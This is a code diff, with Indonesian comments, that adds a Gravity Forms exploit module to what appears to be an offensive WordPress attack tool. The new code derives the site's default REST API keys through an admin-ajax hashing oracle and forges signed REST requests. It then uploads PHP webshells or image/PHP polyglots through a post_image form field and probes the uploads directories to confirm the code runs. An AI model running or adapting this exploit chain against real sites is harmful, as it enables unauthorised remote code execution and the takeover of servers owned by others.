@@ -163,7 +163,22 @@ function gf_parse_forms($html, $pageUrl) {
                 }
             }
         }
-        if ($fileField === 0) continue; // form tanpa File Upload field
+        // field post_image (CVE-2026-121566 / copy_post_image): container ginput_container_post_image
+        // + file input di dalamnya. Form post juga punya post_title dst (bisa kosong -> default title).
+        $postImageField = 0;
+        $picPos = stripos($inner, 'ginput_container_post_image');
+        if ($picPos !== false) {
+            $picSeg = substr($inner, $picPos, 1500);
+            if (preg_match_all('/<input\b[^>]*>/i', $picSeg, $pim, PREG_SET_ORDER)) {
+                foreach ($pim as $pt) {
+                    $ptag = $pt[0];
+                    if (strtolower((string) bbhx_attr($ptag, 'type', '')) !== 'file') continue;
+                    $pname = (string) bbhx_attr($ptag, 'name', '');
+                    if (preg_match('/^input_(\d+)$/', $pname, $pnm)) { $postImageField = (int) $pnm[1]; break; }
+                }
+            }
+        }
+        if ($fileField === 0 && $postImageField === 0) continue; // form tanpa File Upload / post_image field
 
         // hidden + isian required
         $hidden = []; $values = []; $rulesAllowed = null;
@@ -226,6 +241,7 @@ function gf_parse_forms($html, $pageUrl) {
             'settings' => $settings,
             'dir_hash' => gf_state_hash($hidden['state_' . $formId] ?? ''),
             'rules_allowed' => $rulesAllowed,
+            'post_image_field' => $postImageField,
         ];
     }
     return $out;
@@ -432,5 +448,237 @@ function try_gravityforms(Http $h, $shellName, array $opts, $uploadsUrl, $knownP
         . 'Kemungkinan: field fileupload dibatasi ekstensi/required, form requires login, submit divalidasi '
         . 'tolak, atau uploads di-alias (path kandidat dari ' . $uploadsUrl . ')');
     record('gravityforms', ['shell' => null, 'attempts' => $attempts, 'reason' => $reason]);
+    return null;
+}
+
+// ================================================================== CVE-2026-121566 (copy_post_image)
+//
+// Rantai (semua diverifikasi di lab GF 3.2.2 + WP 7.2):
+//   1. Oracle wp_hash() via admin-ajax `gform_submit_form` (GF_Ajax_Handler::submit_form, nopriv).
+//      GFFormDisplay state_<form>.url = [wp_hash(url), wp_hash(base sebelum '?')] (State_Handler::add_url).
+//      - current_page_url = <site_url>?a:   -> base = site_url -> wp_hash(site_url) = dasar PUBLIC key
+//      - current_page_url = <email>?/?a:b   -> base = email    -> wp_hash(email)    = dasar PRIVATE key
+//      Triik '/?': wp_kses_bad_protocol_once skip strip protocol bila bagian sebelum ':' memuat '/?',
+//      dan esc_url gak prepend 'http://' karena string udah ada ':' -> base = email persis.
+//      Default REST v1 key (GFWEBAPI): public = substr(wp_hash(site_url),0,10), private = substr(wp_hash(admin_email),0,15).
+//   2. REST v1 (gfapi_route) dgn signature HMAC-SHA1 "pub:METHOD:path:expires" pakai private key.
+//   3. copy_post_image (GFFormsModel::create_post -> media_handle_upload): field post_image nyimpen URL;
+//      create_post nge-COPY file itu ke wp_upload_dir() (media dir <Y>/<M>) pake wp_basename($url) ->
+//      ekstensi NGgak divalidasi di sini. Jadi kalau URL post_image berakhiran .php (dan file sumbernya
+//      udah mendarat di gravity_forms/<form>-<hash>/<y>/<m>/), .php ke-copy ke media dir + DIEKSEKUSI.
+//   4. Sumber .php: field post_image itu sendiri (file upload input). Gate-nya is_invalid_file
+//      (allow-list field -> skip deny-list; match_file_extension) + check_type_and_ext
+//      (wp_check_filetype_and_ext: finfo konten harus cocok mime ekstensi). Jadi .php mendarat kalau
+//      (a) allowedExtensions field memuat ekstensi payload ATAU site buang ekstensi itu dari deny-list GF,
+//      DAN (b) mimes site memetakan ekstensi ke tipe yang cocok finfo (php -> text/x-php).
+//      Tanpa itu: polyglot image (jpg/png/gif/webp) mendarat + ke-copy, TIDAK dieksekusi.
+
+/** Parse state url (wp_hash) dari respons JSON admin-ajax gform_submit_form. Pure (buat selftest). */
+function gf_oracle_state_url($body, $formId) {
+    $body = (string) $body;
+    $i = strpos($body, '{');
+    $j = strrpos($body, '}');
+    if ($i === false || $j === false || $j <= $i) return null;
+    $data = json_decode(substr($body, $i, $j - $i + 1), true);
+    if (!is_array($data)) return null;
+    $markup = $data['data']['form_markup'] ?? '';
+    if (!is_string($markup)) return null;
+    if (!preg_match("/name='state_" . (int) $formId . "' value='([^']+)'/", $markup, $sm)) return null;
+    $arr = json_decode((string) base64_decode($sm[1]), true);
+    if (!is_array($arr) || !isset($arr[0])) return null;
+    $state = json_decode((string) $arr[0], true);
+    if (!is_array($state) || !isset($state['url'])) return null;
+    return $state['url'];
+}
+
+/**
+ * Oracle wp_hash() -> REST v1 default keys. Return ['pub','priv','priv_email','site_url'] | null.
+ * $emails = kandidat admin_email (urutan); yang pertama ke-hash dipakai buat private key.
+ */
+function gf_oracle_keys(Http $h, $pageUrl, $formId, array $emails = []) {
+    $r = bbhx_fetch_page($h, $pageUrl);
+    if ($r['code'] !== 200 || !preg_match('/"ajax_submission_nonce"\s*:\s*"([a-f0-9]+)"/', (string) $r['body'], $m)) return null;
+    $nonce = $m[1];
+    $ajax = $h->u('/wp-admin/admin-ajax.php');
+    $oracle = function ($curUrl) use ($h, $ajax, $nonce, $formId) {
+        $post = [
+            'action' => 'gform_submit_form', 'gform_ajax_nonce' => $nonce, 'form_id' => (string) $formId,
+            'current_page_url' => $curUrl,
+            'gform_target_page_number_' . (int) $formId => '0',
+            'gform_source_page_number_' . (int) $formId => '0',
+            'gform_theme' => 'gravity-theme',
+        ];
+        $resp = $h->request($ajax, $post);
+        return gf_oracle_state_url($resp['body'], $formId);
+    };
+    $siteUrl = rtrim((string) $h->base, '/');
+    $pubHash = $oracle($siteUrl . '?a:');
+    $pubRaw = is_array($pubHash) ? (string) ($pubHash[1] ?? ($pubHash[0] ?? '')) : (string) $pubHash;
+    $pub = preg_match('/^[a-f0-9]{32,}$/i', $pubRaw) ? substr($pubRaw, 0, 10) : null;
+    $priv = null; $privEmail = null;
+    foreach ($emails as $em) {
+        $em = trim((string) $em);
+        if ($em === '') continue;
+        $h2 = $oracle($em . '?/?a:b');
+        $hRaw = is_array($h2) ? (string) ($h2[1] ?? ($h2[0] ?? '')) : (string) $h2;
+        if (preg_match('/^[a-f0-9]{32,}$/i', $hRaw)) { $priv = substr($hRaw, 0, 15); $privEmail = $em; break; }
+    }
+    return $pub !== null ? ['pub' => $pub, 'priv' => $priv, 'priv_email' => $privEmail, 'site_url' => $siteUrl] : null;
+}
+
+/** URL REST v1 bertanda tangan (signature HMAC-SHA1 "pub:METHOD:path:expires"). Pure (buat selftest). */
+function gf_rest_signed_url($base, $route, $method, $pub, $priv, $expires = null) {
+    $route = (string) $route;
+    $method = strtoupper((string) $method);
+    $expires = $expires !== null ? (int) $expires : time() + 600;
+    $sig = base64_encode(hash_hmac('sha1', $pub . ':' . $method . ':' . strtolower($route) . ':' . $expires, (string) $priv, true));
+    $q = [
+        'gfapi_route' => $route,
+        'api_key' => $pub,
+        'expires' => (string) $expires,
+        'signature' => $sig,
+    ];
+    return rtrim((string) $base, '/') . '/?' . http_build_query($q, '', '&');
+}
+
+/** Kandidat URL mendarat buat vektor copy_post_image: media dir <Y>/<M> (tujuan copy) + gravity_forms <y>/<m> (sumber). */
+function gf_cpi_landing_urls($uploadsUrl, array $cfg, $baseName, $ext) {
+    $urls = [];
+    $up = rtrim((string) $uploadsUrl, '/');
+    $t = time();
+    $months = [date('Y/m', $t), date('Y/m', strtotime('-1 month', $t)), date('Y/m', strtotime('+1 month', $t))];
+    $months = array_values(array_unique($months));
+    // media dir (copy_post_image destination) — duluan (ini yang jadi bukti RCE)
+    foreach ($months as $ym) {
+        foreach ([$baseName . '.' . $ext, $baseName . '1.' . $ext, $baseName . '2.' . $ext] as $cand) {
+            $urls[] = $up . '/' . $ym . '/' . $cand;
+        }
+    }
+    // gravity_forms source dir
+    if (!empty($cfg['dir_hash'])) {
+        $gdir = $up . '/gravity_forms/' . $cfg['form_id'] . '-' . $cfg['dir_hash'];
+        foreach ($months as $ym) {
+            $urls[] = $gdir . '/' . $ym . '/' . $baseName . '.' . $ext;
+        }
+    }
+    return $urls;
+}
+
+/** Rung buat copy_post_image: .php/.pht/.php7/.php8 (shell) dulu, lalu polyglot image. */
+function gf_cpi_rungs() {
+    $out = [];
+    foreach (['php', 'pht', 'php7', 'php8'] as $e) {
+        $out[] = ['ext' => $e, 'content' => null, 'why' => '.' . $e . ' (copy_post_image -> media dir; butuh mimes/finfo cocok)'];
+    }
+    foreach (['jpg', 'webp', 'png', 'gif'] as $e) {
+        $out[] = ['ext' => $e, 'content' => null, 'why' => 'polyglot ' . $e . '+PHP (mendarat+ke-copy, biasanya gak dieksekusi)'];
+    }
+    return $out;
+}
+
+/**
+ * Vektor CVE-2026-121566 (copy_post_image). Return URL shell (media dir) atau null.
+ * Cari form GF dgn field post_image, submit sync multipart (post_image file input = payload),
+ * file mendarat di gravity_forms + create_post nge-copy ke media dir <Y>/<M>. Probing eksekusi.
+ */
+function gf_try_copy_post_image(Http $h, $shellName, array $opts, $uploadsUrl, $knownPatched = false, $version = null) {
+    if (!class_exists('CURLFile')) { warn('gravityforms: butuh CURLFile'); return null; }
+    $baseName = preg_replace('/[^A-Za-z0-9._-]/', '', (string) pathinfo((string) $shellName, PATHINFO_FILENAME));
+    if ($baseName === '' || $baseName === '.') $baseName = 'bbhx';
+
+    $pages = bbhx_page_urls($h);
+    dbg('gravityforms cpi: ' . count($pages) . ' halaman kandidat');
+    $cfgs = []; $seen = [];
+    foreach ($pages as $pu) {
+        if (count($cfgs) >= 2) break;
+        $r = bbhx_fetch_page($h, $pu);
+        if ($r['code'] !== 200 || stripos($r['body'], 'ginput_container_post_image') === false) continue;
+        foreach (gf_parse_forms($r['body'], $pu) as $c) {
+            if (empty($c['post_image_field'])) continue;
+            if (isset($seen[$c['form_id']])) continue;
+            $seen[$c['form_id']] = true;
+            $cfgs[] = $c;
+            if (count($cfgs) >= 2) break;
+        }
+    }
+    if (!$cfgs) {
+        warn('gravityforms: form dgn field post_image gak ketemu di ' . count($pages) . ' halaman kandidat '
+            . '(copy_post_image butuh form post: post_image/post_title; versi <= 3.2.2)');
+        record('gravityforms_cpi', ['shell' => null, 'reason' => 'form post_image gak ketemu']);
+        return null;
+    }
+
+    $attempts = 0; $landed = []; $reason = '';
+    foreach ($cfgs as $c) {
+        $picField = (int) $c['post_image_field'];
+        info('coba form GF post_image: form_id=' . $c['form_id'] . ' post_image input_' . $picField
+            . ($c['dir_hash'] !== '' ? ' dir=<hash ' . substr($c['dir_hash'], 0, 8) . '...>' : ' dir=? (state gak ada!)')
+            . ' allowed=' . json_encode($c['rules_allowed']));
+        $rungs = gf_cpi_rungs();
+        if (is_array($c['rules_allowed']) && $c['rules_allowed'] !== []) {
+            $rungs = array_values(array_filter($rungs, function ($r) use ($c) { return in_array($r['ext'], $c['rules_allowed'], true); }));
+            if (!$rungs) {
+                $reason = 'form ' . $c['form_id'] . ': gak ada rung yang lolos allowed=' . json_encode($c['rules_allowed']);
+                warn('gravityforms cpi: ' . $reason);
+                continue;
+            }
+        }
+        foreach ($rungs as $rung) {
+            $ext = $rung['ext'];
+            $name = $baseName . '.' . $ext;
+            // .php/.pht/.php7/.php8 = shell bbhx penuh; image = polyglot
+            $content = in_array($ext, ['jpg', 'webp', 'png', 'gif'], true) ? gf_rung_content($ext) : shell_code();
+            $payload = gf_payload_file($content);
+            $file = new CURLFile($payload, gf_img_mime($ext), $name);
+            $post = ['gform_submit' => $c['form_id'], 'is_submit_' . $c['form_id'] => '1'];
+            foreach ($c['hidden'] as $k => $v) $post[$k] = $v;
+            foreach ($c['values'] as $k => $v) $post[$k] = $v;
+            $post['gform_target_page_number_' . $c['form_id']] = '0';
+            $post['gform_source_page_number_' . $c['form_id']] = '0';
+            $post['input_' . $picField] = $file;
+            $resp = $h->request($c['action'], $post);
+            if ($resp['code'] !== 200) {
+                dbg('gf cpi ' . $name . ': code ' . $resp['code']);
+                $reason = 'sync ' . $name . ': HTTP ' . $resp['code'];
+                continue;
+            }
+            $attempts++;
+            // validasi? (gform_validation_error di body)
+            if (preg_match('/gform_validation_error[^>]*>([^<]{3,140})/i', (string) $resp['body'], $ve)) {
+                dbg('gf cpi ' . $name . ': ditolak validasi: ' . trim($ve[1]));
+                $reason = $name . ': ' . trim($ve[1]);
+            }
+            $cands = gf_cpi_landing_urls($uploadsUrl, $c, $baseName, $ext);
+            $rungLanded = false;
+            foreach ($cands as $cu) {
+                $p = verify_shell_probe($h, $cu);
+                $rv = $h->request($p['url']);
+                if ($rv['code'] === 200 && has($rv['body'], $p['token'])) {
+                    ok('gravityforms: copy_post_image -> ' . $name . ' ke-copy ke media dir + DIEKSEKUSI -> ' . $cu);
+                    record('gravityforms_cpi', ['form' => $c['form_id'], 'name' => $name, 'shell' => $cu, 'mode' => 'copy_post_image']);
+                    return $cu;
+                }
+                // JANGAN break di kandidat pertama yang "mendarat": file lama (counter) bisa
+                // shadow file baru yang dieksekusi (wp_unique_filename -> bbhx1.php dst). Cek semua.
+                if ($rv['code'] === 200 && (has($rv['body'], 'bbhx webshell') || has($rv['body'], 'BBHX_KEY'))) {
+                    $landed[] = $cu; $rungLanded = true;
+                }
+            }
+            if ($rungLanded) break; // rung keluarga .php ini mendarat statis; rung lain sama -> berhenti
+        }
+    }
+    if ($landed !== []) {
+        $u = $landed[0];
+        warn('gravityforms cpi: file MENDARAT + ke-copy ke media dir tapi TIDAK dieksekusi sbg PHP: ' . $u);
+        dim('polyglot/ekstensi image di-copy copy_post_image ke uploads/<Y>/<M>; .php baru mendarat+eksekusi '
+            . 'kalau allowedExtensions field memuat ekstensi itu (atau deny-list GF dibuang) DAN mimes/finfo site cocok');
+        record('gravityforms_cpi', ['shell' => null, 'landed' => $landed, 'attempts' => $attempts]);
+        return null;
+    }
+    if ($reason !== '') dim('gravityforms cpi: ' . $reason);
+    warn('gravityforms cpi: ' . $attempts . ' percobaan submit post_image, file gak mendarat/eksekusi. '
+        . 'Kemungkinan: post_image field dibatasi ekstensi (allowedExtensions), required field gak terisi, '
+        . 'form requires login, atau mimes/finfo site nolak ekstensi payload');
+    record('gravityforms_cpi', ['shell' => null, 'attempts' => $attempts, 'reason' => $reason]);
     return null;
 }
